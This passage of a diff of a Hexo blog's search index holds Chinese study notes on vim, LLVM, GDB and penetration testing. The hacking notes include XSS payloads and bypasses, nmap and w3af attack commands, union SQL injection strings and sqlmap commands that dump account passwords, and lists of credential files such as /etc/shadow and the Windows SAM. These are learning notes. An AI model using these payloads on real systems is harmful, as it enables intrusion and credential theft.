-​	$：将光标移动到当前行的行尾。
-​	p：在光标位置之后粘贴之前删除的文本块
-vim .vimrc
-setlocal noswapfile “ 不要生成swap文件
-set bufhidden&#x3D;hide “ 当buffer被丢弃的时候隐藏它
-colorscheme evening “ 设定配色方案
-set number “ 显示行号
-set cursorline “ 突出显示当前行
-set ruler “ 打开状态栏标尺
-set shiftwidth&#x3D;2 “ 设定 &lt;&lt; 和 &gt;&gt; 命令移动时的宽度为 2
-set softtabstop&#x3D;2 “ 使得按退格键时可以一次删掉 2 个空格
-set tabstop&#x3D;2 “ 设定 tab 长度为 2
-set nobackup “ 覆盖文件时不备份
-set autochdir “ 自动切换当前目录为当前文件所在的目录
-set backupcopy&#x3D;yes “ 设置备份时的行为为覆盖
-set hlsearch “ 搜索时高亮显示被找到的文本
-set noerrorbells “ 关闭错误信息响铃
-set novisualbell “ 关闭使用可视响铃代替呼叫
-set t_vb&#x3D; “ 置空错误铃声的终端代码
-set matchtime&#x3D;2 “ 短暂跳转到匹配括号的时间
-set magic “ 设置魔术
-set smartindent “ 开启新行时使用智能自动缩进
-set backspace&#x3D;indent,eol,start “ 不设定在插入状态无法用退格键和 Delete 键删除回车符
-set cmdheight&#x3D;1 “ 设定命令行的行数为 1
-set laststatus&#x3D;2 “ 显示状态栏 (默认值为 1, 无法显示状态栏)
-set statusline&#x3D;\ %&lt;%F[%1*%M%*%n%R%H]%&#x3D;\ %y\ %0(%{&amp;fileformat}\ %{&amp;encoding}\ Ln\ %l,\ Col\ %c&#x2F;%L%) “ 设置在状态行显示的信息
-set foldenable “ 开始折叠
-set foldmethod&#x3D;syntax “ 设置语法折叠
-set foldcolumn&#x3D;0 “ 设置折叠区域的宽度
-setlocal foldlevel&#x3D;1 “ 设置折叠层数为 1
-nnoremap  @&#x3D;((foldclosed(line(‘.’)) &lt; 0) ? ‘zc’ : ‘zo’) “ 用空格键来开关折叠
-~&#x2F;.vim&#x2F;autoload&#x2F;它是一个非常重要的目录，尽管听起来比实际复杂。简而言之，它里面放置的是当你真正需要的时候才被自动加载运行的文件，而不是在vim启动时就加载。
-~&#x2F;.vim&#x2F;colors&#x2F;是用来存放vim配色方案的。
-~&#x2F;.vim&#x2F;plugin&#x2F;存放的是每次启动vim都会被运行一次的插件，也就是说只要你想在vim启动时就运行的插件就放在这个目录下。我们可以放从vim-plug官方下载下来的插件.vim
-~&#x2F;.vim&#x2F;syntax&#x2F;语法描述脚本。我们放有关文本（比如c语言）语法相关的插件
-~&#x2F;.vim&#x2F;doc&#x2F;为插件放置文档的地方。例如:help的时候可以用到。
-~&#x2F;.vim&#x2F;ftdetect&#x2F;中的文件同样也会在vim启动时就运行。有些时候可能没有这个目录。ftdetect代表的是“filetype detection（文件类型检测）”。此目录中的文件应该用自动命令（autocommands）来检测和设置文件的类型，除此之外并无其他。也就是说，它们只该有一两行而已。
-&#x2F;.vim&#x2F;ftplugin&#x2F;此目录中的文件有些不同。当vim给缓冲区的filetype设置一个值时，vim将会在&#x2F;.vim&#x2F;ftplugin&#x2F; 目录下来查找和filetype相同名字的文件。例如你运行set filetype&#x3D;derp这条命令后，vim将查找&#x2F;.vim&#x2F;ftplugin&#x2F;derp.vim此文件，如果存在就运行它。不仅如此，它还会运行ftplugin下相同名字的子目录中的所有文件，如&#x2F;.vim&#x2F;ftplugin&#x2F;derp&#x2F;这个文件夹下的文件都会被运行。每次启用时，应该为不同的文件类型设置局部缓冲选项，如果设置为全局缓冲选项的话，将会覆盖所有打开的缓冲区。
-~&#x2F;.vim&#x2F;indent&#x2F;这里面的文件和ftplugin中的很像，它们也是根据它们的名字来加载的。它放置了相关文件类型的缩进。例如python应该怎么缩进，java应该怎么缩进等等。其实放在ftplugin中也可以，但单独列出来只是为了方便文件管理和理解。
-~&#x2F;.vim&#x2F;compiler&#x2F;和indent很像，它放的是相应文件类型应该如何编译的选项。
-&#x2F;.vim&#x2F;after&#x2F;这里面的文件也会在vim每次启动的时候加载，不过是等待&#x2F;.vim&#x2F;plugin&#x2F;加载完成之后才加载after里的内容，所以叫做after。
-~&#x2F;.vim&#x2F;spell&#x2F;拼写检查脚本。
-]]></content>
-      <categories>
-        <category>Computer</category>
-      </categories>
-  </entry>
-  <entry>
-    <title>LLVM</title>
-    <url>/2025/02/04/25013/</url>
-    <content><![CDATA[
-前端（Front-End）：处理高级语言（如 C&#x2F;C++&#x2F;Obj-C）的编译，生成中间表示（IR）
-优化器（Optimizer）：对中间表示进行优化，提高代码执行效率
-后端（Back-End）：将优化后的中间表示转换为目标平台的机器码
-
-当用户编写的 C&#x2F;C++&#x2F;Obj-C 代码输入到 Clang 前端时，Clang 会执行以下步骤：
-
-词法分析（Lexical Analysis）：将源代码转换为标记（tokens）
-语法分析（Syntax Analysis）：将标记转换为抽象语法树（AST）
-语义分析（Semantic Analysis）：检查语义正确性，生成中间表示（IR）
-
-生成的抽象语法树（AST）通过进一步处理，转换为 LLVM 的中间表示（IR）这个中间表示是一种平台无关的低级编程语言，用于连接前端和后端
-在前端，Clang 将高级语言代码转换为为 LLVM 的中间表示（IR）
-LLVM 的优化器
-Analysis pass
-Transform pass
-作用：
-
-常量折叠（Constant Folding）：将编译时已知的常量表达式直接计算并替换。
-循环优化（Loop Optimizations）：如循环展开、循环交换等，以提高循环执行效率。
-死代码消除（Dead Code Elimination）：移除不必要的代码，提高执行效率。 经过优化后的 IR 是一个更高效的中间表示，准备好进行后续的代码生成。
-
-LLVM 后端
-
-指令选择（Instruction Selection）：将 IR 转换为目标架构的汇编指令
-寄存器分配（Register Allocation）：为指令分配合适的寄存器
-指令调度（Instruction Scheduling）：优化指令执行顺序，以提高指令流水线的效率
-代码布局（Code Layout）：调整代码的排列顺序，以适应目标硬件的执行特性
-代码生成（Code Generation）：生成目标平台的汇编代码和最终的机器码。 最终，LLVM 后端输出目标平台的可执行文件
-
-]]></content>
-      <categories>
-        <category>Compiler</category>
-      </categories>
-  </entry>
-  <entry>
-    <title>Hello World</title>
-    <url>/2021/01/01/16107/</url>
-    <content><![CDATA[
-title: Hello World
-Welcome to Hexo! This is your very first post. Check documentation for more info. If you get any problems when using Hexo, you can find the answer in troubleshooting or you can ask me on GitHub.
-Quick StartCreate a new post$ hexo new &quot;My New Post&quot;
-More info: Writing
-Run server$ hexo server
-More info: Server
-Generate static files$ hexo generate
-More info: Generating
-Deploy to remote sites$ hexo deploy
-]]></content>
-      <categories>
-        <category>Notes</category>
-      </categories>
-  </entry>
-  <entry>
-    <title>三种XSS</title>
-    <url>/2021/08/05/25117/</url>
-    <content><![CDATA[存储型：攻击者在页面上插入XSS代码，服务端将数据存入数据库，当用户访问到存在XSS漏洞的页面时，服务端从数据库中取出数据展示到页面上，导致XSS代码执行，达到攻击效果。
-反射型：攻击者在URL中插入XSS代码，服务端将URL中的XSS代码输出到页面上，攻击者将带有XSS代码的URL发送给用户，用户打开后受到XSS攻击。
-dom：攻击者在URL中插入XSS代码，前端页面直接从URL中获取XSS代码并且输出到页面，导致XSS代码的执行，攻击者将带有XSS代码的URL发送给用户，用户打开后受到XSS攻击。
-alert("trick or treat！")
-/**&lt;script&gt;alert(1)&lt;/script&gt; &quot;&gt;&lt;a href=&quot;javascript:alert(1)&quot;&gt;alert&lt;/a&gt; &lt;&quot;
-大小写
-双写
-编码
-修改type&#x3D;”hidden”为button
-鼠标事件（onclick&#x3D;alert(1))
-浅谈XSS攻击的那些事（附常用绕过姿势） - 知乎 (zhihu.com)
-]]></content>
-      <categories>
-        <category>Hacker</category>
-      </categories>
-  </entry>
-  <entry>
-    <title>GDB</title>
-    <url>/2025/02/01/25012/</url>
-    <content><![CDATA[find . -name “*.[ch]” | xargs grep “#include” | sort | uniq 
-gdb 
-l(list) 行号&#x2F;函数名 —— 显示对应的code，每次10行
-r(run) —— F5【无断点直接运行、有断点从第一个断点处开始运行】
-b(breakpoint) + 行号 —— 在那一行打断点
-b 源文件：函数名 —— 在该函数的第一行打上断点
-b 源文件：行号 —— 在该源文件中的这行加上一个断点
-info b —— 查看断点的信息 num编号 type类型 disp转态 address 地址 what 函数行
-breakpoint already hit 1 time【此断点被命中一次】
-d(delete) + 当前要删除断点的编号 —— 删除一个断点【不可以d + 行号】
-若当前没有跳出过gdb，则断点的编号会持续累加
-d   breakpoints —— 删除所有的断点
-disable b(breakpoints) —— 使所有断点无效【默认缺省】
-enable b(breakpoints) —— 使所有断点有效【默认缺省】
-disable b(breakpoint)   编号 —— 使一个断点无效【禁用断点】
-enable b(breakpoint)   编号 —— 使一个断点有效【开启断点】
-相当于VS中的空断点
-enable breakpount —— 使一个断点有效【开启断电】
-n(next) —— 逐过程（即将执行）【相当于F10，为了查找是哪个函数出错了】
-s(step) —— 逐语句【相当于F11，】
-bt —— 看到底层函数调用的过程【函数压栈】
-set var —— 修改变量的值
-p(print) 变量名 —— 打印变量值
-display —— 标记跟踪 display i 每次n查看【变量&#x2F;结构体…】
-undisplay + 变量名编号 —— 取消对先前设置的那些变量的跟踪
-排查问题三剑客
-until + 行号 —— 进行指定位置跳转，执行完区间代码
-finish —— 在一个函数内部，执行到当前函数返回，然后停下来等待命令
-c(continue) —— 从一个断点处，直接运行至下一个断点处【VS下不断按F5】
-]]></content>
-      <categories>
-        <category>Computer</category>
-      </categories>
-  </entry>
-  <entry>
-    <title>kali主机探测</title>
-    <url>/2021/09/13/25661/</url>
-    <content><![CDATA[ping：
-ping -c 5 s 2000 192.168.1.3 发送五个大小为2000字节的数据包（ICMP echo请求）
-arping -c 5 192.168.1.3 只能本地局域网内运行，无法跨路由器和网关，用于测试是否在线
-fping用于同时向多个主机发送ping请求，通过监视目标主机的回复来判断是否可用
-fping将尝试向每个目标发送三个ICMP echo包，如果目标不响应则判断为不可达
-nbtscan可用于通过扫描ip地址获取目标netbios名字信息的工具，生成包含主机ip，netbios计算机名，可用服务，登录用户名和mac地址的报告
--hv查看运行服务
-系统识别：
-p0f：
-p0f -o &#x2F;root&#x2F;p0f.log 把登录信息保存在root&#x2F;p0f.log下
-xprobe2是一个主动的系统识别工具，通过模糊签名匹配，可能性猜测，签名数据库来识别操作系统，终端下输入xprobe2探测目标主机操作系统类型
-]]></content>
-      <categories>
-        <category>Hacker</category>
-      </categories>
-  </entry>
-  <entry>
-    <title>Nmap笔记</title>
-    <url>/2021/02/07/36723/</url>
-    <content><![CDATA[nmap是一款开源、免费的网络探测、安全审计的工具。
-nmap扫描原理：首先判断nmap输入的命令行中是否包含域名，如果包含需要利用DNS服务器进行域名解析，然后发送ICMP Echo Request来探测主机存活性，根据返回的数据表来得到机器信息
-使用指定dns服务器: –dns-servers 8.8.8.8 www.baidu.com
-对于已知主机存活或者防火墙的机器，可以使用-Pn参数停止之前的ICMP请求打到不触发防火墙安全机制
-端口状态:
-open表示端口处于开放状态
-closed 表示端口处于关闭状态;Filterd 表示端口处于过滤无法收到返回的probe状态;
-UnFilterd 表示端口收到返回的probe，但是无法确认;-
-opend&#x2F;UnFilterd 表示端口处于开放或者是过滤状态;
-closed&#x2F;UnFilterd 表示端口处于关闭或著未过滤状态。
--h：查看自带的帮助信息
-nmap参数设置:nmap
-扫描单个目标机器
-扫端口：nmap 192.168.1.1
-tcp全扫描，与目标进行三次握手：nmap -sT 192.168.1.3
-使用syn扫描（半开连接） nmap -sS 192.168.1.3 nmap发送syn包后等待回应，如果接受sys&#x2F;ack包说明端口开放，如果收到rst包说明关闭，如果没有回应或者回应icmp不可达错误消息，说明端口被过滤
-扫描多个目标nmap 192.168.1.1 182.168.1.2 nmap 192.168.1.1-100
-扫描机器的系统和网络版本信息nmap -v -A 192.168.1.254
-如果扫描ipv6只需要加-6即可
-局域网内活跃信息（不进行主机发现）nmap -sn 192.168.1.1-254
-进行全面的扫描 nmap -T4 -A -v（T4表示时间级别配置4级）
-端口扫描nmap -sS （半开放扫描，不建立完整的tcp连接，使用tcp syn方式）
--sT(较慢，建立完整tcp连接)
--sA(检查防火墙的响应，确定防火墙是否屏蔽某个端口) -sU(判断udp端口的情况)
--p扫描指定端口 -F快速模式，默认扫描top100的端口
--sN -p 21,22,80,1433,3389 192.168.1.3 NULL扫描，不会设置任何控制位，-p指对特定端口进行扫描
--sV 192.168.1.3探测服务版本
--sN -p 21,22,80,1433,3306,3389 192.168.1.3 -oX dk.html参数-oX在当前目录下生成dk.html文件用于保存扫描信息
+    <title>W3AF简单应用</title>
+    <url>/2021/08/15/38971/</url>
+    <content><![CDATA[WGF是一个we应用安全的攻击、审计平台，通过增加插件来对功能进行扩展。这是一款用python写的工具，可以查看所有源代码。支持GUL，也支持命令行模式。
+本框架拥有三种类型的插件：漏洞挖掘挖掘(discowe ry)、漏洞分析（aunit）和漏洞攻击(attack)。漏洞挖掘插件只负责一件事情：搜寻新的URL、表单和其它注入点(injection points)。Web spider便是一个经典的漏洞挖掘插件。这个插件以一个URL为输入，然后得到一个或多个注入点。当用户使用多个这种类型的插件时，这些插件会运行这样的循环：如果插件A在第一次运行时发现了一个新的URlL,w3af内核将这个urL传递给插件B。如果插件b发现了一个新的URL，它也将被发送给插件A。这个过程将一直持续下去，所有的插件都将运行工作，占用应用资源，直到无法运行漏洞挖掘应用。
+漏洞分析插件则获取那些漏洞挖掘插件找到的注入点，为了发现漏洞，混洞分析插件会向所有可注入点发送特别设计的数据。例如使用一个漏洞分析插件来获取SQL注入的漏洞。漏涓攻击插件的作用是利用分析插件发现的漏洞。它们通常会得到一个远程服务器的shell，或者一个利用SQL注入漏洞获取的远程数据库表。
+kali终端中输入w3af_console 启动控制台
+help显示可用命令参数，所有菜单均提供help view set back命令
+用view命令列出所有可配置参数，set用于改变一个值，back返回上一层菜单
+输入plugins启动插件
+输入“crawl find_backdoors phpinfo web_spider”，启用 find_backdoors 、phpinfo 和web_spider三个插件
+输入list audit 列出所有用于漏洞的插件
+输入命令”audit blind_sqli file_upload os_commanding sql xss”启用这五个插件
+输入”list output” 设置输出插件。
+输入”output config text_file”设置输出信息的存储文件
+输入”view”查看存储设置参数
+输入”set output_file &#x2F;home&#x2F;w3af.txt”设置输出文件，back返回上一级
+输入”target”、”set target [http://192.168.1.3:8080/2/index.php“ &#x2F;&#x2F;设置目标地址参数
+“star”开始攻击
 ]]></content>
       <categories>
         <category>Hacker</category>
@@ -2541,63 +2565,9 @@ IPv6 不是下一代互联网的全部，而是下一代互联网创新的起点
       </categories>
   </entry>
   <entry>
-    <title>W3AF简单应用</title>
-    <url>/2021/08/15/38971/</url>
-    <content><![CDATA[WGF是一个we应用安全的攻击、审计平台，通过增加插件来对功能进行扩展。这是一款用python写的工具，可以查看所有源代码。支持GUL，也支持命令行模式。
-本框架拥有三种类型的插件：漏洞挖掘挖掘(discowe ry)、漏洞分析（aunit）和漏洞攻击(attack)。漏洞挖掘插件只负责一件事情：搜寻新的URL、表单和其它注入点(injection points)。Web spider便是一个经典的漏洞挖掘插件。这个插件以一个URL为输入，然后得到一个或多个注入点。当用户使用多个这种类型的插件时，这些插件会运行这样的循环：如果插件A在第一次运行时发现了一个新的URlL,w3af内核将这个urL传递给插件B。如果插件b发现了一个新的URL，它也将被发送给插件A。这个过程将一直持续下去，所有的插件都将运行工作，占用应用资源，直到无法运行漏洞挖掘应用。
-漏洞分析插件则获取那些漏洞挖掘插件找到的注入点，为了发现漏洞，混洞分析插件会向所有可注入点发送特别设计的数据。例如使用一个漏洞分析插件来获取SQL注入的漏洞。漏涓攻击插件的作用是利用分析插件发现的漏洞。它们通常会得到一个远程服务器的shell，或者一个利用SQL注入漏洞获取的远程数据库表。
-kali终端中输入w3af_console 启动控制台
-help显示可用命令参数，所有菜单均提供help view set back命令
-用view命令列出所有可配置参数，set用于改变一个值，back返回上一层菜单
-输入plugins启动插件
-输入“crawl find_backdoors phpinfo web_spider”，启用 find_backdoors 、phpinfo 和web_spider三个插件
-输入list audit 列出所有用于漏洞的插件
-输入命令”audit blind_sqli file_upload os_commanding sql xss”启用这五个插件
-输入”list output” 设置输出插件。
-输入”output config text_file”设置输出信息的存储文件
-输入”view”查看存储设置参数
-输入”set output_file &#x2F;home&#x2F;w3af.txt”设置输出文件，back返回上一级
-输入”target”、”set target [http://192.168.1.3:8080/2/index.php“ &#x2F;&#x2F;设置目标地址参数
-“star”开始攻击
-]]></content>
-      <categories>
-        <category>Hacker</category>
-      </categories>
-  </entry>
-  <entry>
-    <title>文件包含漏洞</title>
-    <url>/2021/07/05/39427/</url>
-    <content><![CDATA[include_once()如果该文件中的代码已经被包含了，则不会再次包含
-include与require区别：
-如果有错误，include会继续执行后面的。require则会停止
-highlight_file() 函数对文件进行 PHP 语法高亮显示
-PHP里用点拼接
-PHP中addslashes函数是把单引号、双引号、反斜杠前添加反斜杠
-
-file：&#x2F;&#x2F;—访问本地文件系统
-http：&#x2F;&#x2F;—访问HTTP URL
-ftp：&#x2F;&#x2F;—访问FTP URL
-php：&#x2F;&#x2F;—访问各种I &#x2F; O流
-zlib：&#x2F;&#x2F;—压缩流
-data：&#x2F;&#x2F;—数据（RFC 2397）
-glob：&#x2F;&#x2F;—查找匹配模式的路径名
-phar：&#x2F;&#x2F;— PHP存档
-ssh2：&#x2F;&#x2F;—安全外壳2
-rar：&#x2F;&#x2F;— RAR
-ogg：&#x2F;&#x2F;—音频流
-Expect：&#x2F;&#x2F;—流程交互流
-
-能够打开并包含本地文件的漏洞，被称为本地文件包含漏洞
-远程文件包含漏洞。是指能够包含远程服务器上的文件并执行
-开启：php.ini中的
-allow_url_fopen &#x3D; On
-allow_url_include &#x3D; On
-00%截断：
-由于操作系统使用c语言写的，C语言默认0x00（&#x2F;0）是作为字符串的结尾，操作系统在识别的时候，读取到\0时达到字符串的结束，可以用burp抓包修改
-一些常见的敏感信息路径：
-Windows系统：
-c:\boot.ini &#x2F;&#x2F; 查看系统版本c:\windows\system32\inetsrv\MetaBase.xml &#x2F;&#x2F; IIS配置文件c:\windows\repair\sam &#x2F;&#x2F; 存储Windows系统初次安装的密码c:\ProgramFiles\mysql\my.ini &#x2F;&#x2F; MySQL配置c:\ProgramFiles\mysql\data\mysql\user.MYD &#x2F;&#x2F; MySQL root密码c:\windows\php.ini &#x2F;&#x2F; php 配置信息Linux&#x2F;Unix系统：
-&#x2F;etc&#x2F;passwd &#x2F;&#x2F; 账户信息&#x2F;etc&#x2F;shadow &#x2F;&#x2F; 账户密码文件&#x2F;usr&#x2F;local&#x2F;app&#x2F;apache2&#x2F;conf&#x2F;httpd.conf &#x2F;&#x2F; Apache2默认配置文件&#x2F;usr&#x2F;local&#x2F;app&#x2F;apache2&#x2F;conf&#x2F;extra&#x2F;httpd-vhost.conf &#x2F;&#x2F; 虚拟网站配置&#x2F;usr&#x2F;local&#x2F;app&#x2F;php5&#x2F;lib&#x2F;php.ini &#x2F;&#x2F; PHP相关配置&#x2F;etc&#x2F;httpd&#x2F;conf&#x2F;httpd.conf &#x2F;&#x2F; Apache配置文件&#x2F;etc&#x2F;my.conf &#x2F;&#x2F; mysql 配置文件
+    <title>zip伪加密</title>
+    <url>/2021/02/05/45361/</url>
+    <content><![CDATA[zip伪加密是在文件头的加密标志位做修改，进而再打开文件时识被别为加密压缩包一个 ZIP 文件由三个部分组成：压缩源文件数据区+压缩源文件目录区+压缩源文件目录结束标志压缩源文件数据区：50 4B 03 04：这是头文件标记（0x04034b50）  *14 00：解压文件所需 pkware 版本00 00：全局方式位标记（有无加密）（有加密就是09 00改为00 00 即可打开伪加密zip）08 00：压缩方式5A 7E：最后修改文件时间F7 46：最后修改文件日期16 B5 80 14：CRC-32校验（1480B516）19 00 00 00：压缩后尺寸（25）17 00 00 00：未压缩尺寸（23）07 00：文件名长度00 00：扩展记录长度6B65792E7478740BCECC750E71ABCE48CDC9C95728CECC2DC849AD284DAD0500压缩源文件目录区：*50 4B 01 02：目录中文件文件头标记(0x02014b50)3F 00：压缩使用的 pkware 版本14 00：解压文件所需 pkware 版本00 00：全局方式位标记（有无加密，这个更改这里进行伪加密，改为09 00打开就会提示有密码了）08 00：压缩方式5A 7E：最后修改文件时间F7 46：最后修改文件日期16 B5 80 14：CRC-32校验（1480B516）19 00 00 00：压缩后尺寸（25）17 00 00 00：未压缩尺寸（23）07 00：文件名长度24 00：扩展字段长度00 00：文件注释长度00 00：磁盘开始号00 00：内部文件属性20 00 00 00：外部文件属性00 00 00 00：局部头部偏移量6B65792E7478740A00200000000000010018006558F04A1CC5D001BDEBDD3B1CC5D001BDEBDD3B1CC5D001压缩源文件目录结束标志：50 4B 05 06：目录结束标记00 00：当前磁盘编号00 00：目录区开始磁盘编号01 00：本磁盘上纪录总数01 00：目录区中纪录总数59 00 00 00：目录区尺寸大小3E 00 00 00：目录区对第一张磁盘的偏移量00 00：ZIP 文件注释长度
 ]]></content>
       <categories>
         <category>Hacker</category>
@@ -2762,6 +2732,44 @@ r4: IF  (H1  AND E4)   THEN    H2   (0.2)
 ]]></content>
       <categories>
         <category>Computer</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>Sql注入</title>
+    <url>/2021/02/13/48386/</url>
+    <content><![CDATA[Svstem user()系统用户名user()用户名
+current_user()当前用户名session_user()连接数据库的用户名database()数据库名version()数据库版本@@datadir数据库路径@basedir数据库安装路径@version comoile os操作系统count()返回执行结果数量
+使用?id&#x3D;’ union select ‘null’,’null’,’null’,’null# 判断列数，发现有四列
+4、查看回显位置：?id&#x3D;’ union select ‘1’,’2’,’3’,’4
+5、?id&#x3D;’ union select ‘1’,database(),user(),’4
+查询表：?id&#x3D;’ union select 1,group_concat(table_name),3,4 from information_schema.tables where table_schema&#x3D;database() and ‘1’&#x3D;’1
+7、查询字段：?id&#x3D;’ union select 1,group_concat(column_name),3,4 from information_schema.columns where table_name&#x3D;’stormgroup_member’ and ‘1’&#x3D;’1
+8、查询字段值?id&#x3D;’ union select 1,group_concat(name，password),3,4 from stormgroup_member where ‘1’&#x3D;’1#
+?id&#x3D;’ union select 1,@@datadir,2–+查询根目录
+order by 4 –­­+判断有多少列
+union select 1,2,3 ­­–+判断数据显示点
+union select 1,user(),database()–+­显示出登录用户和数据库名
+union select 1,(select group_concat(table_name) from information_schema.tables where table_schema &#x3D; ‘security’ ),3 –+ 查看数据库有哪些表
+union select 1,(select group_concat(column_name) from information_schema.columns where table_schema &#x3D; ‘security’ and table_name&#x3D;’users’ ),3 –+ 查看对应表有哪些列
+Unionselect1,(selectgroup_concat(concat_ws(0x7e,username,password))from users),3–+ 查看账号密码信息
+union注入过程：
+1.order by确定列数2.观察页面返回，选取可以显示数据的位置，进行下一步的注入3.读库信息4.读表信息5.读字段6.读数据
+sqlmap:
+-u “url”判断是否为注入点,查看服务器系统
+-u “url” –is-dba 当前用户是否为管理员权限
+-u “url” –dbs 列出所有数据库
+-u “url” –current-db 当前数据库
+-u “url” –current-user 当前用户 –users 所有用户
+-u “url” –tables -D 数据库名
+-u “url” –columns -T 表名 -D 数据库名
+-u “url” –dump -C 列名 -T 表名 -D 数据库名
+–is-dba
+注：group_concat()
+1、功能：将group by产生的同一个分组中的值连接起来，返回一个字符串结果。
+2、语法：group_concat( [distinct] 要连接的字段 [order by 排序字段 asc&#x2F;desc ] [separator ‘分隔符’] )
+]]></content>
+      <categories>
+        <category>Hacker</category>
       </categories>
   </entry>
   <entry>
@@ -2982,44 +2990,6 @@ npm install hexo-asset-image –save    # 安装hexo插件  # 这里还要注意
       </categories>
   </entry>
   <entry>
-    <title>Sql注入</title>
-    <url>/2021/02/13/48386/</url>
-    <content><![CDATA[Svstem user()系统用户名user()用户名
-current_user()当前用户名session_user()连接数据库的用户名database()数据库名version()数据库版本@@datadir数据库路径@basedir数据库安装路径@version comoile os操作系统count()返回执行结果数量
-使用?id&#x3D;’ union select ‘null’,’null’,’null’,’null# 判断列数，发现有四列
-4、查看回显位置：?id&#x3D;’ union select ‘1’,’2’,’3’,’4
-5、?id&#x3D;’ union select ‘1’,database(),user(),’4
-查询表：?id&#x3D;’ union select 1,group_concat(table_name),3,4 from information_schema.tables where table_schema&#x3D;database() and ‘1’&#x3D;’1
-7、查询字段：?id&#x3D;’ union select 1,group_concat(column_name),3,4 from information_schema.columns where table_name&#x3D;’stormgroup_member’ and ‘1’&#x3D;’1
-8、查询字段值?id&#x3D;’ union select 1,group_concat(name，password),3,4 from stormgroup_member where ‘1’&#x3D;’1#
-?id&#x3D;’ union select 1,@@datadir,2–+查询根目录
-order by 4 –­­+判断有多少列
-union select 1,2,3 ­­–+判断数据显示点
-union select 1,user(),database()–+­显示出登录用户和数据库名
-union select 1,(select group_concat(table_name) from information_schema.tables where table_schema &#x3D; ‘security’ ),3 –+ 查看数据库有哪些表
-union select 1,(select group_concat(column_name) from information_schema.columns where table_schema &#x3D; ‘security’ and table_name&#x3D;’users’ ),3 –+ 查看对应表有哪些列
-Unionselect1,(selectgroup_concat(concat_ws(0x7e,username,password))from users),3–+ 查看账号密码信息
-union注入过程：
-1.order by确定列数2.观察页面返回，选取可以显示数据的位置，进行下一步的注入3.读库信息4.读表信息5.读字段6.读数据
-sqlmap:
--u “url”判断是否为注入点,查看服务器系统
--u “url” –is-dba 当前用户是否为管理员权限
--u “url” –dbs 列出所有数据库
--u “url” –current-db 当前数据库
--u “url” –current-user 当前用户 –users 所有用户
--u “url” –tables -D 数据库名
--u “url” –columns -T 表名 -D 数据库名
--u “url” –dump -C 列名 -T 表名 -D 数据库名
-–is-dba
-注：group_concat()
-1、功能：将group by产生的同一个分组中的值连接起来，返回一个字符串结果。
-2、语法：group_concat( [distinct] 要连接的字段 [order by 排序字段 asc&#x2F;desc ] [separator ‘分隔符’] )
-]]></content>
-      <categories>
-        <category>Hacker</category>
-      </categories>
-  </entry>
-  <entry>
     <title>CVE-2021-3156 sudo提权漏洞</title>
     <url>/2021/09/06/52578/</url>
     <content><![CDATA[开源poc：https://github.com/blasty/CVE-2021-3156.git
@@ -3057,9 +3027,39 @@ sudo &#x3D;&gt;1.9.5p2
       </categories>
   </entry>
   <entry>
-    <title>zip伪加密</title>
-    <url>/2021/02/05/45361/</url>
-    <content><![CDATA[zip伪加密是在文件头的加密标志位做修改，进而再打开文件时识被别为加密压缩包一个 ZIP 文件由三个部分组成：压缩源文件数据区+压缩源文件目录区+压缩源文件目录结束标志压缩源文件数据区：50 4B 03 04：这是头文件标记（0x04034b50）  *14 00：解压文件所需 pkware 版本00 00：全局方式位标记（有无加密）（有加密就是09 00改为00 00 即可打开伪加密zip）08 00：压缩方式5A 7E：最后修改文件时间F7 46：最后修改文件日期16 B5 80 14：CRC-32校验（1480B516）19 00 00 00：压缩后尺寸（25）17 00 00 00：未压缩尺寸（23）07 00：文件名长度00 00：扩展记录长度6B65792E7478740BCECC750E71ABCE48CDC9C95728CECC2DC849AD284DAD0500压缩源文件目录区：*50 4B 01 02：目录中文件文件头标记(0x02014b50)3F 00：压缩使用的 pkware 版本14 00：解压文件所需 pkware 版本00 00：全局方式位标记（有无加密，这个更改这里进行伪加密，改为09 00打开就会提示有密码了）08 00：压缩方式5A 7E：最后修改文件时间F7 46：最后修改文件日期16 B5 80 14：CRC-32校验（1480B516）19 00 00 00：压缩后尺寸（25）17 00 00 00：未压缩尺寸（23）07 00：文件名长度24 00：扩展字段长度00 00：文件注释长度00 00：磁盘开始号00 00：内部文件属性20 00 00 00：外部文件属性00 00 00 00：局部头部偏移量6B65792E7478740A00200000000000010018006558F04A1CC5D001BDEBDD3B1CC5D001BDEBDD3B1CC5D001压缩源文件目录结束标志：50 4B 05 06：目录结束标记00 00：当前磁盘编号00 00：目录区开始磁盘编号01 00：本磁盘上纪录总数01 00：目录区中纪录总数59 00 00 00：目录区尺寸大小3E 00 00 00：目录区对第一张磁盘的偏移量00 00：ZIP 文件注释长度
+    <title>文件包含漏洞</title>
+    <url>/2021/07/05/39427/</url>
+    <content><![CDATA[include_once()如果该文件中的代码已经被包含了，则不会再次包含
+include与require区别：
+如果有错误，include会继续执行后面的。require则会停止
+highlight_file() 函数对文件进行 PHP 语法高亮显示
+PHP里用点拼接
+PHP中addslashes函数是把单引号、双引号、反斜杠前添加反斜杠
+
+file：&#x2F;&#x2F;—访问本地文件系统
+http：&#x2F;&#x2F;—访问HTTP URL
+ftp：&#x2F;&#x2F;—访问FTP URL
+php：&#x2F;&#x2F;—访问各种I &#x2F; O流
+zlib：&#x2F;&#x2F;—压缩流
+data：&#x2F;&#x2F;—数据（RFC 2397）
+glob：&#x2F;&#x2F;—查找匹配模式的路径名
+phar：&#x2F;&#x2F;— PHP存档
+ssh2：&#x2F;&#x2F;—安全外壳2
+rar：&#x2F;&#x2F;— RAR
+ogg：&#x2F;&#x2F;—音频流
+Expect：&#x2F;&#x2F;—流程交互流
+
+能够打开并包含本地文件的漏洞，被称为本地文件包含漏洞
+远程文件包含漏洞。是指能够包含远程服务器上的文件并执行
+开启：php.ini中的
+allow_url_fopen &#x3D; On
+allow_url_include &#x3D; On
+00%截断：
+由于操作系统使用c语言写的，C语言默认0x00（&#x2F;0）是作为字符串的结尾，操作系统在识别的时候，读取到\0时达到字符串的结束，可以用burp抓包修改
+一些常见的敏感信息路径：
+Windows系统：
+c:\boot.ini &#x2F;&#x2F; 查看系统版本c:\windows\system32\inetsrv\MetaBase.xml &#x2F;&#x2F; IIS配置文件c:\windows\repair\sam &#x2F;&#x2F; 存储Windows系统初次安装的密码c:\ProgramFiles\mysql\my.ini &#x2F;&#x2F; MySQL配置c:\ProgramFiles\mysql\data\mysql\user.MYD &#x2F;&#x2F; MySQL root密码c:\windows\php.ini &#x2F;&#x2F; php 配置信息Linux&#x2F;Unix系统：
